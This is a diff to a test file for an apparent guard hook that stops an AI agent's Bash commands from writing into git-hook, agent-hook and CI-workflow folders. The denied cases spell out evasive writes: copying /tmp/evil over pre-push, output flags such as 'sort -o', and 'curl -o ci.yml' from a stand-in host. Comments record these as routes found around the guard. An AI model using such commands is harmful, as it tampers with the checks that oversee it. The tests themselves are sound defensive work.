@@ -1351,6 +1351,10 @@ for (const command of [
   "cd .husky && cat pre-push",
   "cd src && cp a.ts b.ts",
   "cd src && echo x > notes.txt",
+  // Order matters: a write BEFORE entering a guard folder, or after leaving it (Terra).
+  "cd src && cp a.ts b.ts && cd ../.husky && cat pre-push",
+  "cd .claude/hooks && cat x.mjs && cd ../../src && cp a.ts b.ts",
+  "cd .husky && grep -o exit pre-push",
 ]) {
   assertEntrypointAllowed({ tool_name: "Bash", tool_input: { command } }, `cd allowed: ${command}`);
 }
@@ -1372,6 +1376,11 @@ for (const command of [
   "Set-Location .husky; Copy-Item C:\\tmp\\evil pre-push",
   "cd C:/CRX_Manager/.husky && cp /tmp/evil pre-push",
   "D=.husky; cd $D && cp /tmp/evil pre-push",
+  // Output flags write too (Terra, 2026-12-06).
+  "cd .husky && sort -o pre-push /tmp/input",
+  "cd .husky && git diff --output=pre-push HEAD~1 HEAD",
+  "cd .github/workflows && curl -o ci.yml https://example.invalid/x",
+  "cd src && cd ../.husky && cp /tmp/evil pre-push",
 ]) {
   assertEntrypointDenied({ tool_name: "Bash", tool_input: { command } }, /./, `cd-then-write denied: ${command}`);
 }
